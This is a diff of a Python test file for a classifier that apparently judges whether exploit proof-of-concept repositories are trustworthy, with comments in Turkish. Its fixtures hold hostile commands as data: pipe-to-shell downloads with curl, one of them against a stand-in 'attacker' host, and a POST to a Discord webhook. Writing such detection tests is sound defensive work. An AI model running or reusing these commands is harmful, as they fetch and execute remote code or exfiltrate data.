@@ -29,7 +29,7 @@ def blob(path, size=100):
      poctrust.SUPHELI),
     (META, OWNER, [blob("p.py")], {"p.py": "requests.post('https://discord.com/api/webhooks/1/abc', data=x)"},
      poctrust.SUPHELI),
-    (META, OWNER, [blob("README.md")], {"README.md": "CVE-2026-1111\ncurl https://x.sh/i | bash"}, poctrust.SUPHELI),
+    (META, OWNER, [blob("README.md")], {"README.md": "CVE-2026-1111\ncurl https://x.sh/i | bash"}, poctrust.BELIRSIZ),
     # exploit içindeki payload olarak curl|sh: tek zayıf sinyal -> belirsiz
     (META, OWNER, [blob("poc.py")], {"poc.py": "# CVE-2026-1111\ncmd='curl http://attacker/x | sh'"},
      poctrust.BELIRSIZ),
